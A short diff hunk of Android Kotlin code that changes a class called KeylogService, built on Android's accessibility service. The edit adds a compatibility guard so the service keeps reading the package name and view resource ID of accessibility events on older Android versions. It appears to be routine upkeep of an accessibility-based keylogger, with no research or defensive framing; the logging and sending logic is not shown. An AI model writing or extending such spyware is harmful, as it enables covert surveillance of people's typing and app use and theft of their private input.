@@ -42,7 +42,7 @@ class KeylogService : AccessibilityService() {
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
         event ?: return
         val pkg   = event.packageName?.toString() ?: ""
-        val field = event.viewIdResourceName ?: ""
+        val field = if (android.os.Build.VERSION.SDK_INT >= 18) event.viewIdResourceName ?: "" else ""
 
         when (event.eventType) {
             AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED -> {
